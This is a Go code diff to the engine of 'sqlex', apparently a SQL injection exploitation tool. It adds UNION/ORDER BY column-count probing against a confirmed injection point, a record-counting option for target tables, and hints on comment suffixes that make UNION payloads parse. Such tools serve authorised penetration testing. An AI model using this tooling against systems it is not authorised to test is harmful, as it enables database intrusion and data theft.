@@ -10,6 +10,7 @@ import (
 	"github.com/SobhanYasami/sqlex/internal/config"
 	"github.com/SobhanYasami/sqlex/internal/detection"
 	"github.com/SobhanYasami/sqlex/internal/enumeration"
+	"github.com/SobhanYasami/sqlex/internal/inject"
 	"github.com/SobhanYasami/sqlex/internal/oast"
 	"github.com/SobhanYasami/sqlex/internal/payloads"
 	"github.com/SobhanYasami/sqlex/internal/report"
@@ -17,6 +18,7 @@ import (
 	"github.com/SobhanYasami/sqlex/internal/session"
 	"github.com/SobhanYasami/sqlex/internal/tamper"
 	"github.com/SobhanYasami/sqlex/internal/throttle"
+	"github.com/SobhanYasami/sqlex/internal/union"
 	"github.com/SobhanYasami/sqlex/internal/utils"
 	"github.com/SobhanYasami/sqlex/internal/waf"
 	"github.com/fatih/color"
@@ -277,10 +279,17 @@ func (e *Engine) Run(ctx context.Context) error {
 	if attack01 == nil {
 		attack01 = base
 	}
+	// Inference classifies each response against both reference pages, so the
+	// true page has to survive detection too.
+	e.rs.SetBooleanRefs(injResult.BooleanTrueAttack, attack01)
 	param := injResult.Parameter
 	injType := injResult.InjectionType
 
 	// -- Enumerate --
+
+	if cfg.UnionCols {
+		e.probeUnionColumns(ctx, injResult, headers)
+	}
 
 	if cfg.GetBanner {
 		res, err := e.enum.FetchBanner(ctx, cfg, e.rs, e.client, base, attack01, headers, param, injType, vector, vectorType, sessionPath)
@@ -343,6 +352,15 @@ func (e *Engine) Run(ctx context.Context) error {
 			for i, col := range res.Result {
 				fmt.Fprintf(color.Output, "  [%d] %s\n", i+1, col)
 			}
+		}
+	}
+
+	if cfg.CountOnly && cfg.DB != "" && cfg.Table != "" {
+		n, err := e.enum.CountRecords(ctx, cfg, e.rs, e.client, base, attack01, headers, param, injType, vector, vectorType, sessionPath, cfg.DB, cfg.Table)
+		if err != nil {
+			red.Fprintf(color.Error, "[ERROR] --count: %s\n", err)
+		} else {
+			cyan.Fprintf(color.Output, "[INFO] table '%s.%s' has %d entries\n", cfg.DB, cfg.Table, n)
 		}
 	}
 
@@ -561,7 +579,107 @@ func (e *Engine) printRunStats() {
 // wantsEnumeration reports whether the operator asked for any data extraction.
 func wantsEnumeration(cfg *config.Config) bool {
 	return cfg.GetBanner || cfg.CurrentUser || cfg.CurrentDB || cfg.Hostname ||
-		cfg.GetDBs || cfg.GetTables || cfg.GetColumns || cfg.Dump || cfg.CountOnly
+		cfg.GetDBs || cfg.GetTables || cfg.GetColumns || cfg.Dump || cfg.CountOnly ||
+		cfg.UnionCols
+}
+
+// probeUnionColumns runs the UNION/ORDER BY column-count ramps and reports
+// them. It is deliberately separate from the inference-based enumeration
+// below: it needs no boolean oracle to read data, only the confirmed break-out
+// from detection, so it still works on a target where extraction would be too
+// slow to be worth running.
+func (e *Engine) probeUnionColumns(ctx context.Context, injResult *detection.InjectionResult, headers http.Header) {
+	cfg := e.cfg
+	prefix, suffix := injResult.Prefix, injResult.Suffix
+	if prefix == "" && suffix == "" {
+		yellow.Fprintln(color.Output,
+			"[WARNING] --union-cols: no break-out recorded for this vector; re-run with --flush-session")
+		return
+	}
+	uctx := union.Ctx{
+		Inject: inject.InjectCtx{
+			URL:           cfg.URL,
+			Data:          cfg.Data,
+			Headers:       headers,
+			Parameter:     injResult.Parameter,
+			InjectionType: injResult.InjectionType,
+			IsMultipart:   e.rs.IsMultipart,
+			IsJSON:        e.rs.IsJSON,
+			IsXML:         e.rs.IsXML,
+			Backend:       injResult.Backend,
+		},
+		Base:     injResult.Base,
+		TrueRef:  injResult.BooleanTrueAttack,
+		FalseRef: injResult.BooleanFalseAttack,
+		Prefix:   prefix,
+		Suffix:   suffix,
+		Backend:  injResult.Backend,
+		TextOnly: e.rs.TextOnly,
+		MaxCols:  cfg.UnionColsMax,
+	}
+	res, err := union.Detect(ctx, cfg, e.rs, e.client, uctx)
+	if err != nil {
+		red.Fprintf(color.Error, "[ERROR] --union-cols: %s\n", err)
+		return
+	}
+	if cfg.Verbose >= 2 {
+		for _, pr := range res.Probes {
+			status := "rejected"
+			if pr.Accepted {
+				status = "accepted"
+			}
+			note := pr.Note
+			if note != "" {
+				note = " (" + note + ")"
+			}
+			fmt.Fprintf(color.Output, "  [PROBE] %-46s HTTP %d %6d bytes  %s%s\n",
+				pr.Payload, pr.Status, pr.Length, status, note)
+		}
+	}
+	if res.Count == 0 {
+		yellow.Fprintf(color.Output,
+			"[WARNING] --union-cols: no column count up to %d\n",
+			maxOr(cfg.UnionColsMax, union.DefaultMaxColumns))
+		if res.OrderByRanOut {
+			yellow.Fprintln(color.Output,
+				"[WARNING] every ORDER BY ordinal was accepted, so the ramp never found a boundary; the ordinal is probably being parsed as an expression, not a column position")
+		}
+		if res.NoComment {
+			yellow.Fprintf(color.Output,
+				"[HINT] the confirmed vector ends with %q, not a comment: the rest of the original statement still follows the injection point and no UNION will parse ahead of it. Retry with --suffix '-- ' (or '#').\n",
+				injResult.Suffix)
+		}
+		return
+	}
+	green.Fprintf(color.Output, "[INFO] query returns %d columns\n", res.Count)
+	switch {
+	case res.Agree():
+		cyan.Fprintf(color.Output,
+			"[INFO] confirmed by both ramps: UNION SELECT padding = %d, highest in-range ORDER BY ordinal = %d\n",
+			res.UnionCount, res.OrderByCount)
+	case res.UnionCount > 0 && res.OrderByCount > 0:
+		yellow.Fprintf(color.Output,
+			"[WARNING] ramps disagree: UNION says %d, ORDER BY says %d; trusting UNION, which returns the row\n",
+			res.UnionCount, res.OrderByCount)
+	case res.UnionCount > 0:
+		cyan.Fprintln(color.Output, "[INFO] ORDER BY ramp inconclusive; count is from the UNION ramp alone")
+	default:
+		yellow.Fprintln(color.Output,
+			"[WARNING] UNION ramp never parsed; count is from the ORDER BY ramp alone and is unverified")
+		if res.NoComment {
+			yellow.Fprintf(color.Output,
+				"[HINT] the confirmed vector ends with %q, not a comment; retry with --suffix '-- ' so the UNION is not followed by the rest of the original statement\n",
+				injResult.Suffix)
+		}
+	}
+	cyan.Fprintf(color.Output, "[INFO] union payload: %s\n", res.Payload)
+}
+
+func maxOr(v, fallback int) int {
+	if v <= 0 {
+		return fallback
+	}
+	return v
 }
 
 // buildHeaders merges cfg.Headers and cfg.Cookie into a single http.Header.
